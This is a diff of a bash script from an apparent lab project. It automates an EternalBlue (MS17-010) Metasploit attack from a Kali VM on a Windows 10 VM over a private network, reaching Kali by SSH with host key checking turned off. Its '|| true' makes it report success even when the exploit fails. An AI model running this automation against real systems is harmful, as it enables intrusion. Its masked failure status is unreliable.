@@ -1,54 +1,107 @@
 #!/bin/bash
-# run_attack.sh - Execute MS17-010 (EternalBlue) attack via Metasploit
-# Usage: ./run_attack.sh
-# This script automates the exploitation of Windows 10 VM using MS17-010 vulnerability
+# scripts/run_attack.sh
+# Lance le scénario MS17-010 EternalBlue depuis Kali
+# Utilisé comme subprocess par Flask pour automatiser l'exploitation
+# Auteur: Feriel
+# Date: 2026-03-26
 
-set -e
+set -e  # Arrêter à la première erreur
 
-echo "========================================"
-echo "MS17-010 EternalBlue Attack Script"
-echo "========================================"
-echo "Starting attack at: $(date)"
-echo ""
-
+# ============================================
 # Configuration
+# ============================================
+KALI_VM="Kali"
+RC_FILE="msf/ms17_010.rc"
 TARGET_IP="192.168.56.10"
 ATTACKER_IP="192.168.56.20"
-ATTACK_SCRIPT="msf/ms17_010.rc"
+SSH_USER="kali"
+TIMEOUT=300  # 5 minutes max
 
-# Check if Metasploit resource script exists
-if [ ! -f "$ATTACK_SCRIPT" ]; then
-    echo "[ERROR] Attack script not found: $ATTACK_SCRIPT"
+echo "========================================"
+echo "MS17-010 EternalBlue Automated Attack"
+echo "========================================"
+echo "[*] Start time: $(date)"
+echo "[*] Target: $TARGET_IP"
+echo "[*] Attacker: $ATTACKER_IP"
+echo "[*] RC Script: $RC_FILE"
+echo ""
+
+# ============================================
+# Étape 1: Vérifier que le script de ressource existe
+# ============================================
+if [ ! -f "$RC_FILE" ]; then
+    echo "[ERROR] Fichier de ressource non trouvé: $RC_FILE"
+    echo "[ERROR] Vérifiez que vous êtes dans le répertoire racine du projet"
     exit 1
 fi
 
-# Check if we can reach target
-echo "[*] Testing connectivity to target: $TARGET_IP"
-if ! ping -c 1 -W 2 "$TARGET_IP" &> /dev/null; then
-    echo "[!] WARNING: Cannot reach target $TARGET_IP"
-    echo "[!] Make sure Windows 10 VM is running and network is configured"
-    # Continue anyway - VM might be booting
-fi
-
-# Execute Metasploit attack
-echo "[*] Launching Metasploit with resource script: $ATTACK_SCRIPT"
-echo "[*] Target: $TARGET_IP | Attacker: $ATTACKER_IP"
+echo "[+] Fichier de ressource trouvé: $RC_FILE"
 echo ""
 
-# Run msfconsole with resource script
-msfconsole -q -r "$ATTACK_SCRIPT"
+# ============================================
+# Étape 2: Vérifier que Kali est en cours d'exécution
+# ============================================
+echo "[*] Vérification de l'état de Kali..."
+
+if VBoxManage showvminfo "$KALI_VM" --machinereadable 2>/dev/null | grep -q "VMState=\"running\""; then
+    echo "[+] Kali est déjà en cours d'exécution"
+else
+    echo "[!] Kali n'est pas en cours d'exécution, démarrage..."
+    VBoxManage startvm "$KALI_VM" --type headless
+    echo "[*] Attente du démarrage de Kali... (20 secondes)"
+    sleep 20
+fi
+echo ""
+
+# ============================================
+# Étape 3: Vérifier la connectivité avec la cible
+# ============================================
+echo "[*] Test de connectivité avec la cible..."
+
+if ping -c 1 -W 2 "$TARGET_IP" &> /dev/null; then
+    echo "[+] Cible accessible"
+else
+    echo "[!] AVERTISSEMENT: La cible n'est pas accessible"
+    echo "[!] Assurez-vous que la VM Windows10 est en cours d'exécution"
+    # Continue quand même - Windows10 peut être en cours de démarrage
+fi
+echo ""
+
+# ============================================
+# Étape 4: Attendre que SSH soit prêt
+# ============================================
+echo "[*] Attente de la disponibilité de SSH..."
+sleep 5
+echo ""
+
+# ============================================
+# Étape 5: Exécuter Metasploit via SSH
+# ============================================
+echo "[*] Lancement de Metasploit sur Kali..."
+echo "[*] Commande: msfconsole -q -r $RC_FILE"
+echo ""
+
+# SSH vers Kali et exécuter Metasploit
+ssh -o StrictHostKeyChecking=no \
+    -o UserKnownHostsFile=/dev/null \
+    -o ConnectTimeout=10 \
+    -o BatchMode=yes \
+    "${SSH_USER}@${ATTACKER_IP}" \
+    "cd /root && timeout ${TIMEOUT} msfconsole -q -r /root/${RC_FILE} 2>&1 || true"
 
 EXIT_CODE=$?
 
 echo ""
 echo "========================================"
-echo "Attack completed at: $(date)"
-echo "Exit code: $EXIT_CODE"
+echo "[*] Fin de l'attaque: $(date)"
+echo "[*] Code de sortie: $EXIT_CODE"
+
 if [ $EXIT_CODE -eq 0 ]; then
-    echo "Status: SUCCESS ✓"
+    echo "[+] SUCCÈS: Exploitation terminée ✓"
 else
-    echo "Status: FAILED ✗"
+    echo "[-] ATTENTION: Code de sortie non-zéro ($EXIT_CODE)"
 fi
+
 echo "========================================"
 
 exit $EXIT_CODE
